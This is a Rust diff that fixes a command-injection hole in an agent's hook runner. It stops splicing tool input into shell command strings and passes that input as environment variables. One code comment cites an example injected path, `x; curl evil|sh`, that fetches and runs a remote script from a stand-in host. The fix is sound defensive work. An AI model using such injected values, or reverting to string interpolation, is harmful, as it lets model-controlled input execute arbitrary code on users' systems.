@@ -28,7 +28,11 @@ pub struct HookDef {
     /// File path patterns to match (glob). Empty = match all.
     #[serde(default)]
     pub file_match: Vec<String>,
-    /// Shell command to execute. Supports ${VAR} interpolation.
+    /// Shell command to execute. Tool input is exposed as environment
+    /// variables (`TOOL_INPUT`, `TOOL_INPUT_FILE_PATH`, ...), never spliced
+    /// into this text; reference them with the shell's own syntax
+    /// (`$TOOL_INPUT_FILE_PATH` on POSIX shells, `%TOOL_INPUT_FILE_PATH%` on
+    /// cmd, `$env:TOOL_INPUT_FILE_PATH` on PowerShell).
     pub command: String,
     /// Timeout in ms (default 30000)
     #[serde(default = "default_hook_timeout")]
@@ -213,14 +217,10 @@ fn glob_match(pattern: &str, value: &str) -> bool {
     glob::Pattern::new(pattern).map(|p| p.matches(value)).unwrap_or(false)
 }
 
-/// Interpolate ${VAR} in a command string with provided env vars
-fn interpolate_command(command: &str, env_vars: &HashMap<String, String>) -> String {
-    let mut result = command.to_string();
-    for (key, value) in env_vars {
-        result = result.replace(&format!("${{{}}}", key), value);
-    }
-    result
-}
+// No textual interpolation happens here: every variable (tool input and
+// runtime env alike) is passed through the child's environment, and the shell
+// expands it as data. Substituting values into the command string let a
+// model-controlled path such as `x; curl evil|sh` become shell syntax.
 
 struct HookResult {
     success: bool,
@@ -245,7 +245,6 @@ async fn run_hook_command(
     timeout_ms: u64,
     cwd: &Path,
 ) -> Result<HookResult, HookError> {
-    let interpolated = interpolate_command(command, env_vars);
     let timeout = Duration::from_millis(timeout_ms);
 
     let shell = default_shell();
@@ -257,7 +256,7 @@ async fn run_hook_command(
         "hook executing"
     );
 
-    let mut command_builder = shell_command_builder(&shell, &interpolated, false);
+    let mut command_builder = shell_command_builder(&shell, command, false);
     command_builder.envs(env_vars).current_dir(cwd);
 
     match CommandRunner::new(command_builder).timeout(timeout).run().await {
